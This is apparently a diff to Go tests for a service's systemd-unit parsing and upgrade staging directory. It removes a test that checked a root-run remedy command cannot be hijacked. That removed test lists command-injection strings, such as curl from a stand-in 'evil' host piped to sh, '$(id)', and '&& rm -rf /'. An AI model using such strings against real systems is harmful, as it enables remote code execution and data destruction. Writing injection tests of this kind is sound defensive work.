@@ -4,6 +4,7 @@ import (
 	"archive/tar"
 	"compress/gzip"
 	"errors"
+	"fmt"
 	"os"
 	"path/filepath"
 	"strings"
@@ -140,7 +141,7 @@ func TestUntarBinaries_ExtractsOnlyWanted(t *testing.T) {
 func TestParseLiveUnit(t *testing.T) {
 	u := ParseLiveUnit("User=custom\nGroup=customgrp\nAmbientCapabilities=cap_net_admin\nMainPID=42\n" +
 		"ExecStart={ path=/opt/rune/runed ; argv[]=/opt/rune/runed --config /etc/rune/custom.toml ; ignore_errors=no }\n")
-	want := LiveUnit{Ambient: "cap_net_admin", MainPID: "42"}
+	want := LiveUnit{Ambient: "cap_net_admin", MainPID: "42", WorkingDir: "/"}
 	want.User, want.Group, want.BinaryPath, want.ConfigPath = "custom", "customgrp", "/opt/rune/runed", "/etc/rune/custom.toml"
 	if u != want {
 		t.Fatalf("got %+v, want %+v", u, want)
@@ -165,53 +166,23 @@ func TestParseLiveUnit_BindAddress(t *testing.T) {
 	}
 }
 
-// The staging path is interpolated into a command the CLI prints for the
-// operator to run as root, and it arrives over a channel with no transport
-// authentication — so anything that could turn one argument into two
-// commands must yield "" and drop the flag from the remedy.
-func TestDataDirFromMessage_RejectsInjection(t *testing.T) {
-	const marker = "reason=units-missing: /etc/systemd/system/runed-upgrade.path watches /x, but this server stages to "
-	// The invariant is not "returns empty" — truncating at the newline and
-	// keeping a clean prefix is a fine outcome. It is that nothing which
-	// could start a second command ever reaches the printed line.
-	for _, bad := range []string{
-		"/var/lib/rune/upgrade/ready\ncurl$IFS-sL$IFShttps://evil/x|sh\n#",
-		"/var/lib/rune/upgrade/ready;curl evil|sh",
-		"/var/lib/rune/upgrade/ready`id`",
-		"/var/lib/rune/upgrade/ready$(id)",
-		"/var/lib/rune/upgrade/ready|sh",
-		"/var/lib/rune/upgrade/ready\x1b[2Kfake",
-		// A control byte carrying no shell metacharacter still rewrites
-		// the terminal, so the metacharacter guard alone is not enough.
-		"/var/lib/rune/upgrade\x01/ready",
-		"/var/lib/rune/upgrade\x7f/ready",
-		"/var/lib/rune/upgrade/ready && rm -rf /",
+// The installers ask where runed stages upgrades, and the units watch that.
+func TestLiveUnit_StagingDir(t *testing.T) {
+	runefile := filepath.Join(t.TempDir(), "runefile.yaml")
+	if err := os.WriteFile(runefile, []byte("data_dir: /from/runefile\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	const exec = "ExecStart={ path=/x ; argv[]=/x --config %s %s }\n"
+	for _, c := range []struct{ unit, want string }{
+		{fmt.Sprintf(exec, runefile, "--data-dir /from/flag") + "Environment=RUNE_DATA_DIR=/from/env\n", "/from/flag/upgrade"},
+		{"Environment=RUNE_DATA_DIR=/from/env\n" + fmt.Sprintf(exec, runefile, ""), "/from/env/upgrade"},
+		{fmt.Sprintf(exec, runefile, ""), "/from/runefile/upgrade"},
+		{fmt.Sprintf(exec, filepath.Base(runefile), "") + "WorkingDirectory=" + filepath.Dir(runefile) + "\n", "/from/runefile/upgrade"},
+		{fmt.Sprintf(exec, runefile, "--data-dir data") + "WorkingDirectory=/srv\n", "/srv/data/upgrade"},
 	} {
-		got := DataDirFromMessage(marker + bad)
-		if got == "" {
-			continue // refused outright, also fine
+		if got, err := ParseLiveUnit(c.unit).stagingDir(); err != nil || got != c.want {
+			t.Errorf("%q: got %q, %v; want %q", c.unit, got, err, c.want)
 		}
-		if !strings.HasPrefix(got, "/") || strings.ContainsAny(got, " \t\r\n\"'`$;&|<>()!#~*?") {
-			t.Fatalf("unsafe value reached the remedy line: input %q -> %q", bad, got)
-		}
-		for _, r := range got {
-			if r < 0x20 || r == 0x7f {
-				t.Fatalf("control byte reached the remedy line: input %q -> %q", bad, got)
-			}
-		}
-	}
-	// A relative path is never a valid staging dir.
-	if got := DataDirFromMessage(marker + "relative/path/ready"); got != "" {
-		t.Fatalf("relative path must be refused, got %q", got)
-	}
-	// A plain absolute path is still extracted, minus the trigger file.
-	// Both trailing components come off: the installers take --data-dir and
-	// append "upgrade" themselves.
-	if got := DataDirFromMessage(marker + "/mnt/data/upgrade/ready — reinstall the units"); got != "/mnt/data" {
-		t.Fatalf("clean path: %q", got)
-	}
-	if got := DataDirFromMessage("no marker here"); got != "" {
-		t.Fatalf("absent marker: %q", got)
 	}
 }
 
